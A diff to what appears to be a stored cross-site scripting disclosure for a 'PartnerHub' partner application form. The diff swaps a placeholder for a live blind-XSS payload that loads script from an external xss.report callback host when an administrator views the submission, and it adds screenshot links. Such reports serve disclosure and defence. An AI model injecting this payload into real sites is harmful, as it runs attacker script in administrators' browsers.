@@ -16,34 +16,39 @@ The PartnerHub application form stores user-supplied company, contact, and partn
 6. Open the submitted application and inspect the rendered values.
 7. Verify the proof of script execution in the administrative context.
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
 ```html
-<!-- Insert independently verified test payload here -->
+'"><script src=https://xss.report/c/yash0801></script>
 ```
+
+## POC (Proof of Concept)
 
 **Screenshot 1: Test Input in Company and Contact Information Fields**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/5cb4a831-d105-46d5-9321-d62fec2fd732" />
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/d3a115a8-bc3f-4969-a8ad-3e14fe5975ff" />
 
-**Screenshot 2: Partnership Details Containing Test Input**
+**Screenshot 2: Successful Partner Application Submission**
 
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/4e8a108f-9887-4e49-a563-470d7fcade2b" />
 
-**Screenshot 3: Successful Partner Application Submission**
+**Screenshot 3: Administrative Authentication Interface**
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/ac8a7cd5-e374-4998-96ae-ccd54055db13" />
 
-**Screenshot 4: Administrative Authentication Interface**
+**Screenshot 4: Stored Application Content in the Review Dashboard**
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/53875b8a-ff30-4aaa-b3cc-2d5267a7bd2b" />
 
-**Screenshot 5: Stored Application Content in the Review Dashboard**
+**Screenshot 5: Execution Confirmation Associated with the Administrative Page**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/4f996308-870f-4aeb-a3fe-675597a2ca4c" />
 
-**Screenshot 6: Execution Confirmation Associated with the Administrative Page**
+**Screenshot 6: Callback Evidence Confirming the Affected Browser Context**
 
-
-**Screenshot 7: Callback Evidence Confirming the Affected Browser Context**
-
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/aeb5ef17-eb7c-4b80-bff9-75c2b3a34da8" />
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/5235d91d-05ad-48b4-864b-500c8a2f8a2f" />
 
 ## Impact
 
